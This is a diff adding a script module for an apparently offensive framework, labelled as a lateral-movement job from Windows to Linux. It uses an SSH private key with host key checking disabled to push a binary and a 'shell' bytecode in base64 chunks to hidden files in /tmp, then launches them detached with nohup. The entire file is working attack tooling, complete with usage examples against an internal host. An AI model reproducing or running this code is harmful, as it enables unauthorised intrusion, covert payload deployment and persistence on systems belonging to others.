@@ -1,0 +1,195 @@
+# ssh_write_exec.cube - lateral movement job windows -> linux:
+# push a binary + a bytecode to the linux target over ssh.exe, then launch.
+#
+#   - binaire   -> /tmp/.c (chmod +x)
+#   - bytecode  -> /tmp/.a
+#   - launch    : (nohup /tmp/.c -n /tmp/.a >/dev/null 2>&1 &)
+#
+# Method: the file is base64-encoded by the shared b64 lib (no base64
+# hostcall in the VM: RFC4648 arithmetic, pure VM),
+# split into chunks (~8000 b64 chars = ~6 KB of file, stays under the
+# argv/createmprocess limit), each chunk is pushed via:
+#     ssh -i <key> -o StrictHostKeyChecking=no <user@host> "printf %s <chunk> >> /tmp/.b64"
+# then:
+#     base64 -d /tmp/.b64 > /tmp/.c && chmod +x /tmp/.c
+# Every command carries an `echo CBC_*` marker to verify the
+# return (process.capture gives the merged stdout but not the exit code).
+#
+# Execution goes through the VM's process.capture which, on Windows, does
+# exactly CreateProcessW + stdout/stderr redirection (cf wrappers/exec_capture.cube /
+# src/host_proc.c) - every argv is quoted individually by the VM, the
+# base64 chunks hold no shell metacharacter (A-Za-z0-9+/=), so no extra
+# remote escaping is needed.
+#
+# Usage (job args):
+#   ssh_write_exec.bc <key_file C:\path\id_rsa> <user@10.5.20.20> \
+#                     <local_path_binary> <local_path_bytecode> \
+#                     [ssh_exe=C:\Windows\System32\OpenSSH\ssh.exe] [chunk_b64=8000]
+#
+# Example (real target):
+#   runbc modules/ssh_write_exec.bc C:\ProgramData\k\id_rsa ops@10.5.20.20 \
+#          C:\ProgramData\k\cuber C:\ProgramData\k\shell.bc
+#
+# Local test (linux): pass a fake ssh as the 5th argument (tests/fake_ssh.sh).
+#
+# Compile (job namespace):
+#   python3 tools/cube_lang.py modules/ssh_write_exec.cube -o modules/ssh_write_exec.bc \
+#       --pid-base 3000 --helper-base 6000
+#
+# META name: ssh_write_exec
+# META desc: push binary+bytecode to a linux target over ssh.exe (base64 chunks) and launch
+# META platform: linux
+# META pack: lat
+# META arg: key_file "path to the local SSH private key" required
+# META arg: dest "SSH destination user@host" required
+# META arg: local_path_binary "LOCAL path of the cuber binary to push (/tmp/.c)" required
+# META arg: local_path_bytecode "LOCAL path of the bytecode to push (/tmp/.a)" required
+# META arg: ssh_exe "path to ssh.exe" default=C:\Windows\System32\OpenSSH\ssh.exe
+# META arg: chunk_b64 "base64 chars per pushed chunk" default=8000
+
+# ---- shared libs -----------------------------------------------------------
+
+#import types
+#import b64
+
+# ---- shell helpers ---------------------------------------------------------
+
+SW_SSHEXE = ""
+SW_KEY = ""
+SW_DEST = ""
+
+def sw_read_file(path):
+    # non-raising read (calltry): bytes or nil
+    return fs.read(path)
+
+
+def sw_run_ssh(rcmd):
+    # ssh -i <key> -o StrictHostKeyChecking=no -o BatchMode=yes <user@host> <rcmd>
+    # (BatchMode: no interactive prompt, fast failure if the key is rejected)
+    return process.capture(SW_SSHEXE, "-i", SW_KEY, "-o", "StrictHostKeyChecking=no", "-o", "BatchMode=yes", SW_DEST, rcmd)
+
+
+def sw_ssh_expect(rcmd, marker):
+    # runs rcmd, checks the marker; prints stdout; returns 0 ok / 1 cmd failure / 2 FFI/VM
+    sw_out = calltry(sw_run_ssh, rcmd)
+    if istype(sw_out, types.STRING):
+        if text.contains(sw_out, marker):
+            if sw_out != marker + "\n":
+                print("[ssh]     ", sw_out)
+            return 0
+        print("[ssh] FAIL: expected <", marker, "> not found in the output:")
+        print(sw_out)
+        return 1
+    print("[ssh] could not launch ssh: ", geterr(), " ", sys.errstr(geterr()))
+    return 2
+
+
+def sw_push_b64(data, nbytes_ext):
+    # splits `data` into chunks and pushes the base64 into /tmp/.b64 (created before).
+    # returns 0 ok / 1 failure
+    sw_total = bytes.len(data)
+    sw_off = 0
+    sw_cid = 0
+    while sw_off < sw_total:
+        sw_piece_len = nbytes_ext
+        if sw_off + sw_piece_len > sw_total:
+            sw_piece_len = sw_total - sw_off
+        sw_piece = bytes.slice(data, sw_off, sw_piece_len)
+        sw_cid = sw_cid + 1
+        print("[ssh] chunk ", sw_cid, " (", sw_off, " -> ", sw_off + sw_piece_len, " of ", sw_total, " bytes)")
+        sw_cmd = "printf %s " + b64.encode(sw_piece) + " >> /tmp/.b64 && echo CBC_PUSH_OK"
+        sw_rc = sw_ssh_expect(sw_cmd, "CBC_PUSH_OK")
+        if sw_rc != 0:
+            return 1
+        sw_off = sw_off + sw_piece_len
+    return 0
+
+
+def main():
+    config.set("POLY", "FS", 1)
+    config.set("POLY", "PROC", 1)
+
+    if args.count() < 4:
+        print("usage: ssh_write_exec <key_file> <user@host> <local_path_binary> <local_path_bytecode> [ssh_exe] [chunk_b64]")
+        return 1
+
+    SW_KEY = args.get(0)
+    SW_DEST = args.get(1)
+    sw_bin_path = args.get(2)
+    sw_bc_path = args.get(3)
+    SW_SSHEXE = "C:\\Windows\\System32\\OpenSSH\\ssh.exe"
+    if args.count() >= 5:
+        SW_SSHEXE = args.get(4)
+    sw_chunk = 8000
+    if args.count() >= 6:
+        sw_chunk = args.get_int(5, 8000)
+    if sw_chunk < 100:
+        sw_chunk = 100
+    if sw_chunk > 12000:
+        print("[ssh] chunk > 12000 refused (CreateProcessW limit ~32k chars, headroom)")
+        return 1
+    sw_bpc = sw_chunk * 3 / 4          # bytes per chunk (int)
+
+    print("=== ssh_write_exec: ", SW_DEST, " ===")
+    print("[ssh] binaire  : ", sw_bin_path, " -> /tmp/.c")
+    print("[ssh] bytecode : ", sw_bc_path, " -> /tmp/.a")
+    print("[ssh] ssh      : ", SW_SSHEXE, " key=", SW_KEY, " chunk_b64=", sw_chunk, " (", sw_bpc, " bytes/chunk)")
+
+    # 0. preamble: check that ssh.exe exists (avoids a failing spawn)
+    if fs.exists(SW_SSHEXE):
+        print("[ssh] ssh present: ", SW_SSHEXE)
+    else:
+        print("[ssh] ssh not found: ", SW_SSHEXE)
+        if args.count() < 5:
+            print("[ssh] (no override given as arg 5; on Win10+ the optional OpenSSH feature is required)")
+        return 1
+
+    # 1. read the local files
+    sw_bin = calltry(sw_read_file, sw_bin_path)
+    if istype(sw_bin, types.BYTES):
+        print("[ssh] binary read: ", bytes.len(sw_bin), " bytes")
+    else:
+        print("[ssh] cannot read ", sw_bin_path, " : ", geterr(), " ", sys.errstr(geterr()))
+        return 1
+    sw_bc = calltry(sw_read_file, sw_bc_path)
+    if istype(sw_bc, types.BYTES):
+        print("[ssh] bytecode read: ", bytes.len(sw_bc), " bytes")
+    else:
+        print("[ssh] cannot read ", sw_bc_path, " : ", geterr(), " ", sys.errstr(geterr()))
+        return 1
+
+    # 2. reset the remote temp buffer + connection test
+    print("[ssh] --- phase 1: push the binary to /tmp/.c ---")
+    if sw_ssh_expect("rm -f /tmp/.b64 && echo CBC_RESET_OK", "CBC_RESET_OK") != 0:
+        print("[ssh] ssh connection FAIL - check key/host")
+        return 1
+
+    if sw_push_b64(sw_bin, sw_bpc) != 0:
+        return 1
+    if sw_ssh_expect("base64 -d /tmp/.b64 > /tmp/.c && chmod +x /tmp/.c && echo CBC_DECODE_C_OK", "CBC_DECODE_C_OK") != 0:
+        return 1
+    if sw_ssh_expect("rm -f /tmp/.b64 && ls -la /tmp/.c && echo CBC_SIZE_C_OK", "CBC_SIZE_C_OK") != 0:
+        return 1
+
+    # 3. bytecode -> /tmp/.a
+    print("[ssh] --- phase 2: push the bytecode to /tmp/.a ---")
+    if sw_ssh_expect("rm -f /tmp/.b64 && echo CBC_RESET_OK", "CBC_RESET_OK") != 0:
+        return 1
+    if sw_push_b64(sw_bc, sw_bpc) != 0:
+        return 1
+    if sw_ssh_expect("base64 -d /tmp/.b64 > /tmp/.a && echo CBC_DECODE_A_OK", "CBC_DECODE_A_OK") != 0:
+        return 1
+
+    # 4. detached launch
+    print("[ssh] --- phase 3: launch ---")
+    print("[ssh] commande: (nohup /tmp/.c -n /tmp/.a >/dev/null 2>&1 &)")
+    if sw_ssh_expect("(nohup /tmp/.c -n /tmp/.a >/dev/null 2>&1 &) ; echo CBC_LAUNCH_OK", "CBC_LAUNCH_OK") != 0:
+        print("[ssh] launch FAIL")
+        return 1
+    print("[ssh] remote cleanup")
+    sw_ssh_expect("rm -f /tmp/.b64 && echo CBC_CLEAN_OK", "CBC_CLEAN_OK")
+    print("[ssh] OK: /tmp/.c -n /tmp/.a launched on ", SW_DEST, " (nohup, detached)")
+    print("=== ssh_write_exec: done ===")
+    return 0
+
+main()
